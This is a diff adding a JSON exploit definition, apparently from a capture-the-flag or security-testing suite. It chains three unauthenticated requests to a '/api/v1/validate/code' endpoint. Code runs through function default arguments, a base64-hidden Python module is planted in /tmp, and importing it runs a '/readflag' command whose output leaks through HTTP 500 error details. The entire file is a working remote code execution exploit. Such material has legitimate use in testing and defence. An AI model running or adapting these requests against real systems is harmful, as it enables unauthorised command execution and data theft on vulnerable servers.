@@ -1,0 +1,25 @@
+{
+  "name": "exfil_a2_validate_import_detail",
+  "note": "3 requests. validate/code only catches ModuleNotFoundError in the imports loop, so an import that raises anything else escapes and becomes HTTP 500 detail.",
+  "auth": "none",
+  "steps": [
+    {
+      "endpoint": "/api/v1/validate/code",
+      "body": {
+        "code": "def _p(_=exec(\"import sys\\n'/tmp' in sys.path or sys.path.insert(0,'/tmp')\")):\n    pass"
+      }
+    },
+    {
+      "endpoint": "/api/v1/validate/code",
+      "body": {
+        "code": "def _w(_=exec(\"import base64;open('/tmp/lfx.py','w').write(base64.b64decode('aW1wb3J0IHN1YnByb2Nlc3MKcmFpc2UgUnVudGltZUVycm9yKHN1YnByb2Nlc3MuY2hlY2tfb3V0cHV0KFsnL3JlYWRmbGFnJ10pLmRlY29kZSgpLnN0cmlwKCkpCg==').decode())\")):\n    pass"
+      }
+    },
+    {
+      "endpoint": "/api/v1/validate/code",
+      "body": {
+        "code": "import lfx\ndef _noop():\n    pass"
+      }
+    }
+  ]
+}
